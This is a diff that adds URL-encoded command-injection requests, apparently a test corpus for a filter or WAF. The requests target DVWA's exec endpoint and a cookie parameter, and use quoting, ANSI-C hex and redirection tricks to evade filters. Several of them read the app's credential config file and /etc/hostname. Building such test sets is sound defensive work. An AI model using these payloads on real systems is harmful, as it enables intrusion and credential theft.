@@ -6928,3 +6928,31 @@ POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlenco
 POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=10.254.250.2%3B%7B+echo+ok%3B+%7D&Submit=Submit"
 GET / header="Cookie: cmd=127.0.0.1%3Bset"
 GET / header="Cookie: cmd=127.0.0.1%3Bwhile%20%3A%3Bdo%20php%20-v%3Bbreak%3Bdone"
+
+# --- BaaRai/ARTEX round-3 intruder follow-up (2026-12-26): fully quoted
+#     command words (`;'id'`, `;"whoami"`, `;'cat' '/var/www/html/config/config.inc.php'`),
+#     adjacent quoted fragments (`;'i''d'`, `;"c""a""t"`, `;''"id"`), Bash ANSI-C
+#     quoting (`;$'id'`, `;$'\x69\x64'`), and POSIX prefix redirection/env
+#     assignment commands (`;</var/www/html/config/config.inc.php cat`, `;A=1 id`). ---
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27id%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27whoami%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27cat%27+%27%2Fvar%2Fwww%2Fhtml%2Fconfig%2Fconfig.inc.php%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27id%27+%27-u%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%22php%22+%22-v%22&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%7C%27rev%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%26%26%22set%22&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%28%27id%27%29&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27%2Fbin%2Fcat%27+%2Fetc%2Fhostname&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27i%27%27d%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%22c%22%22a%22%22t%22+index.php&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27%27%22id%22&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B+%27i%27d&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%24%27id%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%24%27%5Cx69%5Cx64%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%3C%2Fvar%2Fwww%2Fhtml%2Fconfig%2Fconfig.inc.php+cat&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B0%3C%2Fvar%2Fwww%2Fhtml%2Fconfig%2Fconfig.inc.php+%27cat%27&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3BA%3D1+id&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3BX%3D1+%27cat%27+%2Fvar%2Fwww%2Fhtml%2Fconfig%2Fconfig.inc.php&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3BIFS%3D%2F+read+a%3Cindex.php&Submit=Submit"
+GET / header="Cookie: cmd=127.0.0.1%3B%27id%27"
+GET / header="Cookie: cmd=127.0.0.1%3BA%3D1%20id"
